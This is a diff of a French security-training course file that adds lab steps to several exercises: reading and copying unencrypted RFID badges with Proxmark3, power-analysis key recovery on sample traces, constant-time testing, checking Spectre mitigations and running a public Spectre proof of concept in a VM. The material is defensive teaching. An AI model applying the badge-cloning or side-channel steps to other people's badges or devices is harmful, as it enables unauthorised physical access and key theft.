-            {cmd:"# lire SON badge ancien (125 kHz) et observer l'identifiant en clair, puis tenter avec un badge chiffré", exp:"On démontre qu'un badge non chiffré révèle son identifiant, alors qu'un badge chiffré ne le livre pas tel quel.", expect:"Badge ancien : identifiant lisible et copiable. Badge chiffré/à authentification : la simple lecture ne suffit pas à le cloner. On voit pourquoi migrer est essentiel."}
+            {cmd:"# lire SON badge ancien (125 kHz) et observer l'identifiant en clair, puis tenter avec un badge chiffré", exp:"On démontre qu'un badge non chiffré révèle son identifiant, alors qu'un badge chiffré ne le livre pas tel quel.", expect:"Badge ancien : identifiant lisible et copiable. Badge chiffré/à authentification : la simple lecture ne suffit pas à le cloner. On voit pourquoi migrer est essentiel."},
+            {cmd:"# Proxmark3 :  lf search", exp:"Sur TON badge 125 kHz, on lance la recherche basse fréquence.", expect:"Pour un badge non chiffré (EM4100/HID Prox), l'identifiant s'affiche en clair, copiable sur un T5577 vierge → démonstration du risque, sur tes propres badges uniquement."},
+            {cmd:"# Proxmark3 :  hf search   (badge 13,56 MHz type DESFire)", exp:"On compare avec un badge haute fréquence chiffré à authentification mutuelle.", expect:"Le badge chiffré ne livre aucun secret exploitable à la simple lecture → non clonable ainsi. La parade concrète = migrer vers ces badges."}
           ],
           errors:["Lire/cloner le badge d'autrui : interdit sans mandat.","Croire que tous les badges se valent : la techno chiffrée change tout."]
         },
@@ -3833,7 +3871,9 @@ const BOOK = {
           env:"Étude : relier une vraie campagne documentée (fiche ATT&CK d'un groupe) à ses phases.",
           tools:["MITRE ATT&CK Navigator"],
           steps:[
-            {cmd:"# consulter la fiche ATT&CK d'un groupe et cartographier ses techniques par tactique", exp:"On transforme une liste de techniques en une histoire : par où l'acteur entre, comment il persiste, comment il exfiltre.", expect:"Les techniques se rangent par tactique (colonnes). On voit la campagne comme un parcours, et où placer des capteurs/obstacles à chaque étape."}
+            {cmd:"# consulter la fiche ATT&CK d'un groupe et cartographier ses techniques par tactique", exp:"On transforme une liste de techniques en une histoire : par où l'acteur entre, comment il persiste, comment il exfiltre.", expect:"Les techniques se rangent par tactique (colonnes). On voit la campagne comme un parcours, et où placer des capteurs/obstacles à chaque étape."},
+            {cmd:"# ATT&CK Navigator : nouvelle couche, colorer les techniques que TU détectes", exp:"On cartographie sa propre couverture de détection sur la matrice.", expect:"La matrice colorée fait apparaître tes trous par tactique (ex. mouvement latéral peu couvert) → tu sais où placer un capteur en priorité."},
+            {cmd:"# relier le parcours « rançongiciel » (Annexe D) aux tactiques, phase par phase", exp:"On déroule une vraie histoire d'attaque le long de la kill chain.", expect:"Accès initial (phishing) → persistance → élévation → mouvement latéral → chiffrement : chaque flèche est une occasion d'arrêter l'attaquant avant l'impact (défense en profondeur)."}
           ],
           errors:["Croire qu'une seule défense suffit : une APT contourne un contrôle isolé.","Voir chaque alerte isolément au lieu de reconstituer la chaîne."]
         },
@@ -4222,7 +4262,9 @@ const BOOK = {
           env:"Recherche spécialisée ; hors portée d'un labo logiciel. On étudie le principe et les défenses.",
           tools:["(matériel de mesure spécialisé — étude conceptuelle)"],
           steps:[
-            {cmd:"# étude conceptuelle : comprendre pourquoi un branchement dépendant de la clé apparaît dans une trace de consommation", exp:"On relie la logique du code à son empreinte physique mesurable.", expect:"Un code dont le chemin dépend de la clé produit des traces différentes selon la clé : d'où l'intérêt d'opérations à flot constant et de contre-mesures (masquage, bruit)."}
+            {cmd:"# étude conceptuelle : comprendre pourquoi un branchement dépendant de la clé apparaît dans une trace de consommation", exp:"On relie la logique du code à son empreinte physique mesurable.", expect:"Un code dont le chemin dépend de la clé produit des traces différentes selon la clé : d'où l'intérêt d'opérations à flot constant et de contre-mesures (masquage, bruit)."},
+            {cmd:"# ChipWhisperer (Jupyter) : charger des traces d'exemple et tracer la consommation d'un AES", exp:"Sur des traces fournies (aucun matériel requis), on visualise l'empreinte d'un chiffrement.", expect:"Les tours d'AES apparaissent dans la trace ; une analyse par corrélation (CPA) fait ressortir l'octet de clé le plus probable — le principe de la DPA, en labo logiciel."},
+            {cmd:"dudect ./routine_crypto   # test de dépendance au secret", exp:"Côté défense, on vérifie qu'une routine s'exécute à flot constant (indépendant du secret).", expect:"Si le temps/le chemin dépend du secret, l'outil le signale ; une implémentation à flot constant ne montre aucune dépendance → la contre-mesure logicielle est mesurable."}
           ],
           errors:["Croire que le chiffrement logiciel 'suffit' sur un composant physiquement accessible.","Négliger les contre-mesures matérielles sur des dispositifs embarqués sensibles."]
         },
@@ -4260,7 +4302,9 @@ const BOOK = {
           env:"Étude conceptuelle + vérification des correctifs sur SA machine.",
           tools:["outils de vérification de l'OS (état des mitigations)"],
           steps:[
-            {cmd:"# vérifier sur SA machine l'état des mitigations Spectre/Meltdown rapporté par l'OS", exp:"On contrôle que les correctifs matériels/OS sont appliqués.", expect:"L'OS indique les mitigations actives pour chaque variante. Des mitigations manquantes signalent un système à mettre à jour (micro-code, noyau)."}
+            {cmd:"# vérifier sur SA machine l'état des mitigations Spectre/Meltdown rapporté par l'OS", exp:"On contrôle que les correctifs matériels/OS sont appliqués.", expect:"L'OS indique les mitigations actives pour chaque variante. Des mitigations manquantes signalent un système à mettre à jour (micro-code, noyau)."},
+            {cmd:"grep . /sys/devices/system/cpu/vulnerabilities/*", exp:"Sous Linux, on lit l'état rapporté par le noyau pour chaque faille micro-architecturale.", expect:"Chaque fichier (meltdown, spectre_v1, spectre_v2…) indique « Mitigation: … » (corrigé) ou « Vulnerable » (à mettre à jour : micro-code/noyau)."},
+            {cmd:"# en VM : compiler et lancer un PoC Spectre v1 public (lecture d'un buffer via le cache)", exp:"Démonstration pédagogique sur une machine de test, dans le même processus.", expect:"Le PoC reconstruit octet par octet une chaîne secrète du même processus via le canal cache → la fuite spéculative devient concrète, sans quitter ta VM."}
           ],
           errors:["Croire qu'un logiciel 'sécurisé' est à l'abri : ces fuites sont au niveau matériel.","Désactiver les mitigations pour la performance sur un système sensible."]
         },
